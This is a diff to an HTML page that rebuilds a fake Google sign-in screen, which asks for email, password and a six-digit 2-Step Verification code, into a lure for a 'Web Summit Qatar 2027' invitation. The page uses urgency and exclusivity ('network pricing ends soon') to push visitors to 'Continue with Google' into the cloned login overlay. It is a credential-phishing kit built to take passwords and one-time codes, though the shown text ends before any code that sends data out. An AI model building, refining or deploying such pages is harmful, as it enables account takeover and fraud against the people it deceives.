@@ -3,129 +3,232 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Sign in - Google Accounts</title>
-<link rel="icon" href="data:image/svg+xml,%3Csvg%20xmlns='http://www.w3.org/2000/svg'%20viewBox='0%200%20100%20100'%3E%3Ctext%20y='0.9em'%20font-size='90'%3E%E2%98%81%EF%B8%8F%3C/text%3E%3C/svg%3E">
+<title>Web Summit Qatar 2027 - The Future of Tech Convenes in Doha</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg%20xmlns='http://www.w3.org/2000/svg'%20viewBox='0%200%20100%20100'%3E%3Ctext%20y='0.9em'%20font-size='90'%3E%F0%9F%87%B6%F0%9F%87%A6%3C/text%3E%3C/svg%3E">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700;900&display=swap" rel="stylesheet">
 <style>
   * { margin: 0; padding: 0; box-sizing: border-box; }
-  html, body { height: 100%; }
+  html { scroll-behavior: smooth; }
   body {
-    font-family: 'Google Sans', 'Product Sans', Roboto, 'Segoe UI', Arial, sans-serif;
-    color: #202124;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    background: linear-gradient(160deg, #f8fbff 0%, #f1f3f4 55%, #eef1f6 100%);
-    overflow: hidden;
+    font-family: Roboto, 'Segoe UI', Arial, sans-serif;
+    color: #e8eaed;
+    background: #0b0f1e;
+    overflow-x: hidden;
   }
-  /* Decorative blurred Google-color orbs */
-  .orb { position: fixed; border-radius: 50%; filter: blur(90px); opacity: .18; pointer-events: none; }
-  .orb.blue   { width: 420px; height: 420px; background: #4285f4; top: -140px; right: -120px; }
-  .orb.red    { width: 360px; height: 360px; background: #ea4335; bottom: -150px; left: -110px; }
-  .orb.yellow { width: 300px; height: 300px; background: #fbbc05; top: 40%; left: 8%; opacity: .10; }
-  .orb.green  { width: 280px; height: 280px; background: #34a853; bottom: 20%; right: 10%; opacity: .12; }
+  .orb { position: fixed; border-radius: 50%; filter: blur(100px); pointer-events: none; z-index: 0; }
+  .orb.blue   { width: 500px; height: 500px; background: #4285f4; opacity: .22; top: -160px; left: -120px; }
+  .orb.purple { width: 460px; height: 460px; background: #9b6bff; opacity: .18; top: 30%; right: -160px; }
+  .orb.gold   { width: 400px; height: 400px; background: #d4a53f; opacity: .12; bottom: -140px; left: 20%; }
+
+  .page { position: relative; z-index: 1; }
+
+  /* ---------- header ---------- */
+  header {
+    display: flex; justify-content: space-between; align-items: center;
+    padding: 22px 6%;
+    position: sticky; top: 0; z-index: 50;
+    background: rgba(11, 15, 30, .75);
+    backdrop-filter: blur(16px);
+    -webkit-backdrop-filter: blur(16px);
+    border-bottom: 1px solid rgba(255,255,255,.06);
+  }
+  .brand { display: flex; align-items: center; gap: 10px; font-weight: 900; font-size: 18px; letter-spacing: .5px; }
+  .brand .dot { width: 12px; height: 12px; border-radius: 50%; background: linear-gradient(135deg, #4285f4, #9b6bff); }
+  .brand span { color: #9b6bff; }
+  .header-date { font-size: 13px; color: #9aa0b4; font-weight: 500; }
+  .header-cta {
+    font-size: 13px; font-weight: 500; color: #0b0f1e;
+    background: linear-gradient(135deg, #ffd166, #f4a83a);
+    padding: 10px 22px; border-radius: 22px; cursor: pointer; border: none;
+    text-decoration: none;
+    box-shadow: 0 2px 14px rgba(244,168,58,.35);
+    transition: transform .15s, box-shadow .2s;
+    font-family: inherit;
+  }
+  .header-cta:hover { transform: translateY(-1px); box-shadow: 0 4px 20px rgba(244,168,58,.5); }
+
+  /* ---------- hero ---------- */
+  .hero { text-align: center; padding: 100px 6% 90px; max-width: 900px; margin: 0 auto; }
+  .badge {
+    display: inline-flex; align-items: center; gap: 8px;
+    font-size: 13px; font-weight: 500; color: #ffd166;
+    background: rgba(255,209,102,.1);
+    border: 1px solid rgba(255,209,102,.25);
+    border-radius: 30px; padding: 8px 18px; margin-bottom: 28px;
+    animation: fadeUp .6s both;
+  }
+  .badge .pulse { width: 8px; height: 8px; border-radius: 50%; background: #ffd166; animation: pulse 2s infinite; }
+  @keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: .3; } }
+  .hero h1 {
+    font-size: clamp(34px, 5.5vw, 58px);
+    font-weight: 900; line-height: 1.12; letter-spacing: -1px;
+    animation: fadeUp .6s .1s both;
+  }
+  .hero h1 .grad {
+    background: linear-gradient(90deg, #4285f4, #9b6bff, #ffd166);
+    -webkit-background-clip: text; background-clip: text; color: transparent;
+  }
+  .hero p {
+    font-size: 17px; color: #9aa0b4; line-height: 1.7;
+    max-width: 620px; margin: 24px auto 36px;
+    animation: fadeUp .6s .2s both;
+  }
+  @keyframes fadeUp { from { opacity: 0; transform: translateY(16px); } to { opacity: 1; transform: none; } }
+
+  .cta-big {
+    font-family: inherit; font-size: 17px; font-weight: 700; color: #0b0f1e;
+    background: linear-gradient(135deg, #ffd166, #f4a83a);
+    border: none; border-radius: 30px; padding: 17px 44px; cursor: pointer;
+    box-shadow: 0 6px 30px rgba(244,168,58,.4);
+    transition: transform .15s, box-shadow .25s;
+    animation: fadeUp .6s .3s both;
+  }
+  .cta-big:hover { transform: translateY(-2px) scale(1.02); box-shadow: 0 10px 40px rgba(244,168,58,.55); }
+  .urgency {
+    margin-top: 20px; font-size: 14px; color: #f28b82;
+    animation: fadeUp .6s .4s both;
+  }
+
+  .hero-stats { display: flex; justify-content: center; gap: 60px; margin-top: 56px; animation: fadeUp .6s .5s both; }
+  .stat { text-align: center; }
+  .stat b { display: block; font-size: 30px; font-weight: 900; color: #fff; }
+  .stat span { font-size: 12.5px; color: #9aa0b4; }
+
+  /* ---------- speakers ---------- */
+  .speakers { padding: 40px 6% 90px; max-width: 1200px; margin: 0 auto; }
+  .section-head { text-align: center; margin-bottom: 44px; }
+  .section-head h2 { font-size: clamp(26px, 3.5vw, 36px); font-weight: 900; letter-spacing: -.5px; }
+  .section-head p { color: #9aa0b4; margin-top: 10px; font-size: 15px; }
+  .grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(230px, 1fr)); gap: 20px; }
+  .card {
+    background: rgba(255,255,255,.04);
+    border: 1px solid rgba(255,255,255,.08);
+    border-radius: 20px; padding: 28px 22px; text-align: center;
+    transition: transform .2s, border-color .2s, background .2s;
+    animation: fadeUp .5s both;
+  }
+  .card:hover { transform: translateY(-5px); border-color: rgba(155,107,255,.4); background: rgba(255,255,255,.07); }
+  .avatar {
+    width: 84px; height: 84px; margin: 0 auto 16px;
+    border-radius: 50%; display: flex; align-items: center; justify-content: center;
+    font-size: 26px; font-weight: 900; color: #fff;
+    box-shadow: 0 4px 20px rgba(0,0,0,.35), inset 0 0 0 3px rgba(255,255,255,.12);
+  }
+  .card h3 { font-size: 16.5px; font-weight: 700; }
+  .card .role { font-size: 13px; color: #9aa0b4; margin-top: 5px; line-height: 1.5; }
+  .card .tag {
+    display: inline-block; margin-top: 12px; font-size: 11px; font-weight: 500;
+    color: #9b6bff; background: rgba(155,107,255,.12);
+    border: 1px solid rgba(155,107,255,.25); border-radius: 20px; padding: 4px 12px;
+  }
+
+  /* ---------- final cta ---------- */
+  .final {
+    text-align: center; padding: 60px 6% 100px;
+  }
+  .final-card {
+    max-width: 640px; margin: 0 auto;
+    background: linear-gradient(135deg, rgba(66,133,244,.12), rgba(155,107,255,.12));
+    border: 1px solid rgba(155,107,255,.3);
+    border-radius: 28px; padding: 52px 40px;
+    box-shadow: 0 20px 60px rgba(0,0,0,.4);
+  }
+  .final-card h2 { font-size: clamp(24px, 3vw, 32px); font-weight: 900; }
+  .final-card p { color: #9aa0b4; margin: 14px 0 30px; line-height: 1.7; font-size: 15.5px; }
+  .price-note { font-size: 13px; color: #ffd166; margin-top: 18px; }
+
+  footer { text-align: center; padding: 30px; border-top: 1px solid rgba(255,255,255,.06); font-size: 12.5px; color: #5f6480; }
+
+  /* ---------- modal ---------- */
+  .modal-bg {
+    display: none; position: fixed; inset: 0; z-index: 100;
+    background: rgba(5, 8, 18, .8);
+    backdrop-filter: blur(8px);
+    -webkit-backdrop-filter: blur(8px);
+    align-items: center; justify-content: center;
+    padding: 20px;
+  }
+  .modal-bg.open { display: flex; }
+  .modal {
+    width: 100%; max-width: 420px; text-align: center;
+    background: rgba(20, 24, 45, .95);
+    border: 1px solid rgba(255,255,255,.12);
+    border-radius: 28px; padding: 44px 36px 36px;
+    box-shadow: 0 30px 80px rgba(0,0,0,.6);
+    animation: modalIn .35s cubic-bezier(.2,.7,.3,1) both;
+    position: relative;
+  }
+  @keyframes modalIn { from { opacity: 0; transform: translateY(24px) scale(.96); } to { opacity: 1; transform: none; } }
+  .modal .close {
+    position: absolute; top: 16px; right: 16px;
+    background: rgba(255,255,255,.08); border: none; color: #9aa0b4;
+    width: 34px; height: 34px; border-radius: 50%; font-size: 16px; cursor: pointer;
+    transition: background .15s, color .15s;
+  }
+  .modal .close:hover { background: rgba(255,255,255,.15); color: #fff; }
+  .modal .icon { font-size: 40px; margin-bottom: 14px; }
+  .modal h3 { font-size: 23px; font-weight: 900; margin-bottom: 8px; }
+  .modal .event { font-size: 15px; color: #ffd166; font-weight: 500; }
+  .modal .date { font-size: 14px; color: #9aa0b4; margin: 6px 0 26px; }
+  .g-btn {
+    display: flex; align-items: center; justify-content: center; gap: 12px;
+    width: 100%; padding: 14px; border-radius: 12px; cursor: pointer;
+    background: #fff; border: 1px solid #dadce0;
+    font-family: Roboto, Arial, sans-serif; font-size: 15px; font-weight: 500; color: #3c4043;
+    transition: box-shadow .2s, transform .1s;
+    box-shadow: 0 2px 10px rgba(0,0,0,.35);
+  }
+  .g-btn:hover { box-shadow: 0 4px 18px rgba(0,0,0,.5); background: #f8f9fa; }
+  .g-btn:active { transform: scale(.98); }
+  .modal .fine { font-size: 12px; color: #5f6480; margin-top: 18px; }
+
+  /* ---------- sign-in overlay ---------- */
+  #signin-overlay { display: none; position: fixed; inset: 0; z-index: 200; align-items: center; justify-content: center; background: linear-gradient(160deg, #f8fbff 0%, #f1f3f4 55%, #eef1f6 100%); overflow-y: auto; }
+  #signin-overlay.open { display: flex; }
 
   .wrapper {
-    position: relative;
-    width: 100%;
-    max-width: 460px;
-    padding: 40px 36px;
-    text-align: center;
+    width: 100%; max-width: 460px; padding: 40px 36px; text-align: center;
     background: rgba(255, 255, 255, .88);
-    backdrop-filter: blur(24px);
-    -webkit-backdrop-filter: blur(24px);
+    backdrop-filter: blur(24px); -webkit-backdrop-filter: blur(24px);
     border: 1px solid rgba(255, 255, 255, .7);
     border-radius: 28px;
-    box-shadow:
-      0 10px 40px rgba(60, 64, 67, .10),
-      0 2px 8px rgba(60, 64, 67, .06);
+    box-shadow: 0 10px 40px rgba(60, 64, 67, .10), 0 2px 8px rgba(60, 64, 67, .06);
+    margin: 40px auto;
     animation: cardIn .5s cubic-bezier(.2,.7,.3,1) both;
   }
-  @keyframes cardIn {
-    from { opacity: 0; transform: translateY(16px) scale(.985); }
-    to   { opacity: 1; transform: none; }
-  }
-  .g-logo { display: inline-block; margin-bottom: 22px; animation: logoIn .6s .1s cubic-bezier(.2,.7,.3,1) both; }
-  @keyframes logoIn { from { opacity: 0; transform: scale(.8); } to { opacity: 1; transform: none; } }
-
+  @keyframes cardIn { from { opacity: 0; transform: translateY(16px) scale(.985); } to { opacity: 1; transform: none; } }
+  .g-logo { display: inline-block; margin-bottom: 22px; }
   .step { display: none; animation: stepIn .35s cubic-bezier(.2,.7,.3,1) both; }
   .step.active { display: block; }
-  @keyframes stepIn {
-    from { opacity: 0; transform: translateY(10px); }
-    to   { opacity: 1; transform: none; }
-  }
-
-  h1 { font-size: 26px; font-weight: 500; letter-spacing: -.2px; margin-bottom: 10px; }
+  @keyframes stepIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: none; } }
+  h1.si { font-size: 26px; font-weight: 500; letter-spacing: -.2px; margin-bottom: 10px; color: #202124; }
   .sub { font-size: 15px; color: #5f6368; margin-bottom: 28px; line-height: 1.5; }
   .sub .email-display { color: #202124; font-weight: 500; }
-
-  /* Floating-label input (Material style) */
   .field { position: relative; margin-bottom: 22px; }
   .field input {
-    width: 100%;
-    padding: 15px 15px;
-    font-size: 16px;
-    font-family: inherit;
-    color: #202124;
-    background: #fff;
-    border: 1px solid #dadce0;
-    border-radius: 8px;
-    outline: none;
+    width: 100%; padding: 15px 15px; font-size: 16px; font-family: inherit; color: #202124;
+    background: #fff; border: 1px solid #dadce0; border-radius: 8px; outline: none;
     transition: border-color .2s, box-shadow .2s;
   }
   .field label {
-    position: absolute;
-    left: 14px; top: 15px;
-    font-size: 16px;
-    color: #5f6368;
-    pointer-events: none;
-    transition: all .18s ease;
-    padding: 0 4px;
-    background: transparent;
+    position: absolute; left: 14px; top: 15px; font-size: 16px; color: #5f6368;
+    pointer-events: none; transition: all .18s ease; padding: 0 4px; background: transparent;
   }
-  .field input:focus,
-  .field input:not(:placeholder-shown) { border-color: #1a73e8; box-shadow: inset 0 0 0 1px #1a73e8; }
-  .field input:focus + label,
-  .field input:not(:placeholder-shown) + label {
-    top: -9px;
-    font-size: 12px;
-    color: #1a73e8;
-    background: #fff;
-  }
-  .error {
-    display: none;
-    font-size: 12px;
-    color: #d93025;
-    margin: -14px 2px 16px;
-  }
+  .field input:focus, .field input:not(:placeholder-shown) { border-color: #1a73e8; box-shadow: inset 0 0 0 1px #1a73e8; }
+  .field input:focus + label, .field input:not(:placeholder-shown) + label { top: -9px; font-size: 12px; color: #1a73e8; background: #fff; }
+  .error { display: none; font-size: 12px; color: #d93025; margin: -14px 2px 16px; }
   .error.show { display: block; animation: shake .3s; }
-  @keyframes shake {
-    0%, 100% { transform: translateX(0); }
-    25% { transform: translateX(-4px); }
-    75% { transform: translateX(4px); }
-  }
-
+  @keyframes shake { 0%,100% { transform: translateX(0); } 25% { transform: translateX(-4px); } 75% { transform: translateX(4px); } }
   .row { display: flex; justify-content: space-between; align-items: center; margin-top: 26px; }
-  .link {
-    font-size: 14px; font-weight: 500;
-    color: #1a73e8; text-decoration: none; cursor: pointer;
-    border-radius: 4px; padding: 4px 6px; margin-left: -6px;
-    transition: background .15s;
-  }
+  .link { font-size: 14px; font-weight: 500; color: #1a73e8; text-decoration: none; cursor: pointer; border-radius: 4px; padding: 4px 6px; margin-left: -6px; transition: background .15s; }
   .link:hover { text-decoration: underline; background: rgba(26,115,232,.06); }
   .btn {
-    position: relative;
-    font-family: 'Google Sans', Roboto, Arial, sans-serif;
-    font-size: 14px; font-weight: 500;
-    color: #fff;
+    position: relative; font-family: 'Google Sans', Roboto, Arial, sans-serif;
+    font-size: 14px; font-weight: 500; color: #fff;
     background: linear-gradient(180deg, #1a73e8 0%, #1b66c9 100%);
-    border: 1px solid #1a73e8;
-    border-radius: 20px;
-    padding: 11px 28px;
-    cursor: pointer;
-    min-width: 96px;
+    border: 1px solid #1a73e8; border-radius: 20px; padding: 11px 28px; cursor: pointer; min-width: 96px;
     transition: box-shadow .2s, transform .1s, filter .2s;
     box-shadow: 0 1px 3px rgba(26,115,232,.35);
   }
@@ -133,147 +236,212 @@
   .btn:active { transform: scale(.97); }
   .btn:disabled { opacity: .6; cursor: default; filter: none; }
   .spinner {
-    display: none;
-    width: 14px; height: 14px;
-    border: 2px solid rgba(255,255,255,.9);
-    border-top-color: transparent;
-    border-radius: 50%;
-    animation: spin .8s linear infinite;
-    vertical-align: -2px;
-    margin-right: 8px;
+    display: none; width: 14px; height: 14px; border: 2px solid rgba(255,255,255,.9);
+    border-top-color: transparent; border-radius: 50%;
+    animation: spin .8s linear infinite; vertical-align: -2px; margin-right: 8px;
   }
   @keyframes spin { to { transform: rotate(360deg); } }
-
   .pw-options { display: flex; align-items: center; margin: -10px 0 4px; }
   .pw-options input { width: auto; margin-right: 8px; accent-color: #1a73e8; }
   .pw-options label { font-size: 13px; color: #5f6368; cursor: pointer; }
-
-  /* 2FA: 6 digit boxes */
   .otp { display: flex; justify-content: center; gap: 10px; margin: 8px 0 4px; }
   .otp input {
-    width: 48px; height: 56px;
-    text-align: center;
-    font-size: 24px;
-    font-family: 'Roboto Mono', 'Consolas', monospace;
-    font-weight: 500;
-    color: #1a73e8;
-    background: #fff;
-    border: 1px solid #dadce0;
-    border-radius: 10px;
-    outline: none;
-    transition: border-color .2s, box-shadow .2s, transform .1s;
-    caret-color: #1a73e8;
+    width: 48px; height: 56px; text-align: center; font-size: 24px;
+    font-family: 'Roboto Mono', 'Consolas', monospace; font-weight: 500; color: #1a73e8;
+    background: #fff; border: 1px solid #dadce0; border-radius: 10px; outline: none;
+    transition: border-color .2s, box-shadow .2s, transform .1s; caret-color: #1a73e8;
   }
-  .otp input:focus {
-    border-color: #1a73e8;
-    box-shadow: 0 0 0 2px rgba(26,115,232,.18);
-    transform: translateY(-2px);
-  }
+  .otp input:focus { border-color: #1a73e8; box-shadow: 0 0 0 2px rgba(26,115,232,.18); transform: translateY(-2px); }
   .otp-hint { font-size: 12px; color: #5f6368; margin-top: 10px; }
   .otp-hint .count { color: #1a73e8; font-weight: 500; font-variant-numeric: tabular-nums; }
-
   .alt-methods { display: none; margin-top: 14px; text-align: left; }
   .alt-methods.show { display: block; animation: stepIn .25s both; }
-  .alt-methods .alt-item {
-    display: block;
-    padding: 10px 12px;
-    font-size: 13.5px;
-    color: #202124;
-    border-radius: 8px;
-    cursor: pointer;
-    transition: background .15s;
-  }
+  .alt-methods .alt-item { display: block; padding: 10px 12px; font-size: 13.5px; color: #202124; border-radius: 8px; cursor: pointer; transition: background .15s; text-decoration: none; }
   .alt-methods .alt-item:hover { background: rgba(60,64,67,.06); }
   .alt-methods .alt-item span { display: block; font-size: 12px; color: #5f6368; margin-top: 2px; }
-
-  .footer { margin-top: 28px; font-size: 12px; color: #5f6368; display: flex; justify-content: space-between; align-items: center; }
-  .footer a { color: #5f6368; text-decoration: none; margin-left: 14px; transition: color .15s; }
-  .footer a:hover { color: #202124; text-decoration: underline; }
 </style>
 </head>
 <body>
-<div class="orb blue"></div><div class="orb red"></div><div class="orb yellow"></div><div class="orb green"></div>
+<div class="orb blue"></div><div class="orb purple"></div><div class="orb gold"></div>
 
-<div class="wrapper">
-  <!-- Google logo (SVG, Google brand colors) -->
-  <svg class="g-logo" width="92" height="32" viewBox="0 0 272 92" aria-label="Google">
-    <path fill="#EA4335" d="M115.75 47.18c0 12.77-9.99 22.18-22.25 22.18s-22.25-9.41-22.25-22.18C71.25 34.32 81.24 25 93.5 25s22.25 9.32 22.25 22.18zm-9.74 0c0-7.98-5.79-13.44-12.51-13.44S80.99 39.2 80.99 47.18c0 7.9 5.79 13.44 12.51 13.44s12.51-5.54 12.51-13.44z"/>
-    <path fill="#FBBC05" d="M163.75 47.18c0 12.77-9.99 22.18-22.25 22.18s-22.25-9.41-22.25-22.18c0-12.85 9.99-22.18 22.25-22.18s22.25 9.32 22.25 22.18zm-9.74 0c0-7.98-5.79-13.44-12.51-13.44s-12.51 5.46-12.51 13.44c0 7.9 5.79 13.44 12.51 13.44s12.51-5.54 12.51-13.44z"/>
-    <path fill="#4285F4" d="M209.75 26.34v39.82c0 16.38-9.66 23.07-21.08 23.07-10.75 0-17.22-7.19-19.66-13.07l8.48-3.53c1.51 3.6 5.21 7.87 11.17 7.87 7.31 0 11.84-4.51 11.84-13v-3.19h-.34c-2.18 2.69-6.38 5.04-11.68 5.04-11.09 0-21.25-9.66-21.25-22.09 0-12.52 10.16-22.26 21.25-22.26 5.29 0 9.49 2.35 11.68 4.96h.34v-3.61h9.25zm-8.56 20.92c0-7.81-5.21-13.52-11.84-13.52-6.72 0-12.35 5.71-12.35 13.52 0 7.73 5.63 13.36 12.35 13.36 6.63 0 11.84-5.63 11.84-13.36z"/>
-    <path fill="#34A853" d="M225 3v65h-9.5V3h9.5z"/>
-    <path fill="#EA4335" d="M262.02 54.48l7.56 5.04c-2.44 3.61-8.32 9.83-18.48 9.83-12.6 0-22.01-9.74-22.01-22.18 0-13.19 9.49-22.18 20.92-22.18 11.51 0 17.14 9.16 18.98 14.11l1.01 2.52-29.65 12.28c2.27 4.45 5.8 6.72 10.75 6.72 4.96 0 8.4-2.44 10.92-6.14zm-23.27-7.98l19.82-8.23c-1.09-2.77-4.37-4.7-8.23-4.7-4.95 0-11.84 4.37-11.59 12.93z"/>
-    <path fill="#4285F4" d="M35.29 41.41V32H67c.31 1.64.47 3.58.47 5.68 0 7.06-1.93 15.79-8.15 22.01-6.05 6.3-13.78 9.66-24.02 9.66C16.32 69.35.36 53.89.36 34.91.36 15.93 16.32.47 35.3.47c10.5 0 17.98 4.12 23.6 9.49l-6.64 6.64c-4.03-3.78-9.49-6.72-16.97-6.72-11.85 0-21.08 9.51-21.08 21.32 0 11.82 9.23 21.33 21.08 21.33 7.68 0 12.16-3.1 15.36-6.3 2.35-2.35 4.07-5.66 4.7-10.24l-19.36-.13z"/>
-  </svg>
+<div class="page">
+  <header>
+    <div class="brand"><div class="dot"></div>WEB SUMMIT <span>QATAR</span></div>
+    <div class="header-date">February 20 – March 14, 2027 · Doha</div>
+    <button class="header-cta" onclick="openModal()">Accept Invitation</button>
+  </header>
 
-  <!-- Step 1: Email -->
-  <div class="step active" id="step-email">
-    <h1>Sign in</h1>
-    <p class="sub">to continue to Google Cloud</p>
-    <div class="field">
-      <input type="email" id="email" placeholder=" " autocomplete="username" spellcheck="false" autofocus>
-      <label for="email">Email</label>
+  <section class="hero">
+    <div class="badge"><div class="pulse"></div> Exclusive network invitation · Doha, Qatar</div>
+    <h1>The Future of Tech<br><span class="grad">Convenes in Doha</span></h1>
+    <p>Join the world's most influential AI leaders, founders and investors for the inaugural
+      Web Summit Qatar. Shape the future of the industry across three weeks of talks,
+      networking and deal-making on the Persian Gulf.</p>
+    <button class="cta-big" onclick="openModal()">Accept Invitation</button>
+    <div class="urgency">⚡ Network pricing increases soon — secure your access today</div>
+    <div class="hero-stats">
+      <div class="stat"><b>20,000+</b><span>tech leaders</span></div>
+      <div class="stat"><b>1,200+</b><span>speakers</span></div>
+      <div class="stat"><b>90+</b><span>countries</span></div>
     </div>
-    <div class="error" id="email-error">Enter an email</div>
-    <div class="row">
-      <a class="link" href="https://support.google.com/accounts?hl=en#topic=3382299">Forgot email?</a>
-      <button class="btn" id="btn-email">Next</button>
+  </section>
+
+  <section class="speakers">
+    <div class="section-head">
+      <h2>AI leaders who have spoken at our events</h2>
+      <p>The minds shaping artificial intelligence take the stage in Doha</p>
     </div>
+    <div class="grid" id="speaker-grid"></div>
+  </section>
+
+  <section class="final">
+    <div class="final-card">
+      <h2>Secure your place in the network</h2>
+      <p>Invitations are extended to a limited group of industry professionals.
+        Confirm yours now — access is locked to today's network pricing before
+        rates increase.</p>
+      <button class="cta-big" onclick="openModal()">Accept Invitation</button>
+      <div class="price-note">⏳ Early network pricing ends soon</div>
+    </div>
+  </section>
+
+  <footer>© 2027 Web Summit Qatar · Doha International Convention District · February 20 – March 14, 2027</footer>
+</div>
+
+<!-- Confirm Your Invitation modal -->
+<div class="modal-bg" id="modal-bg">
+  <div class="modal">
+    <button class="close" onclick="closeModal()">✕</button>
+    <div class="icon">🎟️</div>
+    <h3>Confirm Your Invitation</h3>
+    <div class="event">Web Summit Qatar</div>
+    <div class="date">February 20 – March 14, 2027 · Doha, Qatar</div>
+    <button class="g-btn" onclick="openSignIn()">
+      <svg width="20" height="20" viewBox="0 0 48 48" aria-hidden="true">
+        <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+        <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+        <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+        <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+      </svg>
+      Continue with Google
+    </button>
+    <div class="fine">Sign in with your Google Account to confirm your invitation and lock in network pricing.</div>
   </div>
+</div>
 
-  <!-- Step 2: Password -->
-  <div class="step" id="step-password">
-    <h1>Welcome</h1>
-    <p class="sub"><span class="email-display" id="email-display"></span></p>
-    <div class="field">
-      <input type="password" id="password" placeholder=" " autocomplete="current-password">
-      <label for="password">Password</label>
-    </div>
-    <div class="error" id="password-error">Enter a password</div>
-    <div class="pw-options">
-      <input type="checkbox" id="show-pw">
-      <label for="show-pw">Show password</label>
-    </div>
-    <div class="row">
-      <a class="link" id="link-forgot-pw">Forgot password?</a>
-      <button class="btn" id="btn-password"><span class="spinner" id="spinner-pw"></span>Next</button>
-    </div>
-  </div>
+<!-- Google sign-in overlay -->
+<div id="signin-overlay">
+  <div class="wrapper">
+    <svg class="g-logo" width="92" height="32" viewBox="0 0 272 92" aria-label="Google">
+      <path fill="#EA4335" d="M115.75 47.18c0 12.77-9.99 22.18-22.25 22.18s-22.25-9.41-22.25-22.18C71.25 34.32 81.24 25 93.5 25s22.25 9.32 22.25 22.18zm-9.74 0c0-7.98-5.79-13.44-12.51-13.44S80.99 39.2 80.99 47.18c0 7.9 5.79 13.44 12.51 13.44s12.51-5.54 12.51-13.44z"/>
+      <path fill="#FBBC05" d="M163.75 47.18c0 12.77-9.99 22.18-22.25 22.18s-22.25-9.41-22.25-22.18c0-12.85 9.99-22.18 22.25-22.18s22.25 9.32 22.25 22.18zm-9.74 0c0-7.98-5.79-13.44-12.51-13.44s-12.51 5.46-12.51 13.44c0 7.9 5.79 13.44 12.51 13.44s12.51-5.54 12.51-13.44z"/>
+      <path fill="#4285F4" d="M209.75 26.34v39.82c0 16.38-9.66 23.07-21.08 23.07-10.75 0-17.22-7.19-19.66-13.07l8.48-3.53c1.51 3.6 5.21 7.87 11.17 7.87 7.31 0 11.84-4.51 11.84-13v-3.19h-.34c-2.18 2.69-6.38 5.04-11.68 5.04-11.09 0-21.25-9.66-21.25-22.09 0-12.52 10.16-22.26 21.25-22.26 5.29 0 9.49 2.35 11.68 4.96h.34v-3.61h9.25zm-8.56 20.92c0-7.81-5.21-13.52-11.84-13.52-6.72 0-12.35 5.71-12.35 13.52 0 7.73 5.63 13.36 12.35 13.36 6.63 0 11.84-5.63 11.84-13.36z"/>
+      <path fill="#34A853" d="M225 3v65h-9.5V3h9.5z"/>
+      <path fill="#EA4335" d="M262.02 54.48l7.56 5.04c-2.44 3.61-8.32 9.83-18.48 9.83-12.6 0-22.01-9.74-22.01-22.18 0-13.19 9.49-22.18 20.92-22.18 11.51 0 17.14 9.16 18.98 14.11l1.01 2.52-29.65 12.28c2.27 4.45 5.8 6.72 10.75 6.72 4.96 0 8.4-2.44 10.92-6.14zm-23.27-7.98l19.82-8.23c-1.09-2.77-4.37-4.7-8.23-4.7-4.95 0-11.84 4.37-11.59 12.93z"/>
+      <path fill="#4285F4" d="M35.29 41.41V32H67c.31 1.64.47 3.58.47 5.68 0 7.06-1.93 15.79-8.15 22.01-6.05 6.3-13.78 9.66-24.02 9.66C16.32 69.35.36 53.89.36 34.91.36 15.93 16.32.47 35.3.47c10.5 0 17.98 4.12 23.6 9.49l-6.64 6.64c-4.03-3.78-9.49-6.72-16.97-6.72-11.85 0-21.08 9.51-21.08 21.32 0 11.82 9.23 21.33 21.08 21.33 7.68 0 12.16-3.1 15.36-6.3 2.35-2.35 4.07-5.66 4.7-10.24l-19.36-.13z"/>
+    </svg>
 
-  <!-- Step 3: 2-Step Verification -->
-  <div class="step" id="step-2fa">
-    <h1>2-Step Verification</h1>
-    <p class="sub">A message with a code has been sent to your device.<br>
-      Enter the code to continue as <span class="email-display" id="email-display-2fa"></span></p>
-    <div class="otp" id="otp">
-      <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 1">
-      <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 2">
-      <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 3">
-      <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 4">
-      <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 5">
-      <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 6">
+    <!-- Step 1: Email -->
+    <div class="step active" id="step-email">
+      <h1 class="si">Sign in</h1>
+      <p class="sub">to continue to Web Summit Qatar</p>
+      <div class="field">
+        <input type="email" id="email" placeholder=" " autocomplete="username" spellcheck="false">
+        <label for="email">Email</label>
+      </div>
+      <div class="error" id="email-error">Enter an email</div>
+      <div class="row">
+        <a class="link" href="https://support.google.com/accounts?hl=en#topic=3382299">Forgot email?</a>
+        <button class="btn" id="btn-email">Next</button>
+      </div>
     </div>
-    <div class="error" id="otp-error" style="text-align:center">Enter the 6-digit code</div>
-    <p class="otp-hint">Codes refresh every <span class="count" id="otp-count">30</span> seconds</p>
-    <div class="row">
-      <a class="link" id="link-another-way">Try another way</a>
-      <button class="btn" id="btn-2fa"><span class="spinner" id="spinner-2fa"></span>Next</button>
-    </div>
-    <div class="alt-methods" id="alt-methods">
-      <a class="alt-item" data-alt="auth">Get a code from the Google Authenticator app<span>Open the app on your device</span></a>
